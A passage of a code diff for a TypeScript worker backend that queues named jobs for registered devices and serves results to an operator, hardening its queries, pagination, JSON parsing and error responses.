-          `INSERT INTO jobs (id, device_id, name, args, created_at) VALUES (?, ?, ?, ?, ?)`
+        const resolved = await resolveDeviceId(
+          env,
+          optString(body, 'deviceId', 128),
+          optString(body, 'email', 254),
+        );
+        if ('error' in resolved) return json({ error: resolved.error }, resolved.status, req, env);
+
+        const jobId = body.jobId === undefined ? crypto.randomUUID() : validateId(String(body.jobId), 'jobId');
+        const now = Date.now();
+        const inserted = await env.DB.prepare(
+          `INSERT INTO jobs (id, device_id, name, args, created_at, status, attempts, expires_at)
+           VALUES (?, ?, ?, ?, ?, 'queued', 0, ?)
+           ON CONFLICT(id) DO NOTHING
+           RETURNING id`,
         )
-          .bind(jobId, resolved.id, body.name, JSON.stringify(body.args || {}), Date.now())
-          .run();
-        return json({ ok: true, jobId, deviceId: resolved.id }, 200, req);
+          .bind(jobId, resolved.id, name, argsText, now, now + JOB_TTL_MS)
+          .first<{ id: string }>();
+        if (!inserted) return json({ error: 'job already exists' }, 409, req, env);
+        return json({ ok: true, jobId, deviceId: resolved.id }, 200, req, env);
       }
 
       if (path === '/op/results' && req.method === 'GET') {
-        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req);
+        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
         const deviceId = url.searchParams.get('deviceId');
-        const limit = Math.min(Number(url.searchParams.get('limit') || 20), 100);
+        const limit = parseLimit(url, 20, 100);
+        const offset = parseOffset(url);
         let q = `SELECT id, job_id, device_id, name, ok, payload, error, created_at FROM results`;
-        const binds: (string | number)[] = [];
+        const binds: unknown[] = [];
         if (deviceId) {
           q += ` WHERE device_id = ?`;
           binds.push(deviceId);
         }
-        q += ` ORDER BY created_at DESC LIMIT ?`;
-        binds.push(limit);
+        q += ` ORDER BY created_at DESC LIMIT ? OFFSET ?`;
+        binds.push(limit, offset);
         const { results } = await env.DB.prepare(q)
           .bind(...binds)
           .all<{
@@ -425,8 +737,8 @@ export default {
             device_id: string;
             name: string;
             ok: number;
-            payload: string;
-            error: string;
+            payload: string | null;
+            error: string | null;
             created_at: number;
           }>();
         return json(
@@ -436,20 +748,22 @@ export default {
             deviceId: r.device_id,
             name: r.name,
             ok: !!r.ok,
-            data: r.payload ? JSON.parse(r.payload) : null,
+            data: r.payload ? safeJsonParse<unknown>(r.payload, null) : null,
             error: r.error,
             createdAt: r.created_at,
           })),
           200,
-          req
+          req,
+          env,
         );
       }
 
       if (path.startsWith('/op/result/') && req.method === 'GET') {
-        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req);
+        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
         const jobId = path.slice('/op/result/'.length);
         const row = await env.DB.prepare(
-          `SELECT id, job_id, device_id, name, ok, payload, error, created_at FROM results WHERE job_id = ? ORDER BY created_at DESC LIMIT 1`
+          `SELECT id, job_id, device_id, name, ok, payload, error, created_at FROM results
+           WHERE job_id = ? ORDER BY created_at DESC LIMIT 1`,
         )
           .bind(jobId)
           .first<{
@@ -458,11 +772,11 @@ export default {
             device_id: string;
             name: string;
             ok: number;
-            payload: string;
-            error: string;
+            payload: string | null;
+            error: string | null;
             created_at: number;
           }>();
-        if (!row) return json({ error: 'not found' }, 404, req);
+        if (!row) return json({ error: 'not found' }, 404, req, env);
         return json(
           {
             id: row.id,
@@ -470,18 +784,44 @@ export default {
             deviceId: row.device_id,
             name: row.name,
             ok: !!row.ok,
-            data: row.payload ? JSON.parse(row.payload) : null,
+            data: row.payload ? safeJsonParse<unknown>(row.payload, null) : null,
             error: row.error,
             createdAt: row.created_at,
           },
           200,
-          req
+          req,
+          env,
         );
       }
 
-      return json({ error: 'not found', path }, 404, req);
+      const knownPaths = new Set([
+        '/online',
+        '/users',
+        '/api/register',
+        '/api/login',
+        '/api/me',
+        '/api/logout',
+        '/device/register',
+        '/device/result',
+        '/op/devices',
+        '/op/enqueue',
+        '/op/results',
+      ]);
+      if (
+        knownPaths.has(path) ||
+        path.startsWith('/device/poll/') ||
+        path.startsWith('/op/result/')
+      ) {
+        return json({ error: 'method not allowed' }, 405, req, env);
+      }
+
+      return json({ error: 'not found', path }, 404, req, env);
     } catch (e) {
-      return json({ error: e instanceof Error ? e.message : String(e) }, 500, req);
+      if (e instanceof HttpError) {
+        return json({ error: e.message }, e.status, req, env);
+      }
+      console.error('worker_error', e);
+      return json({ error: 'internal error' }, 500, req, env);
     }
   },
 };
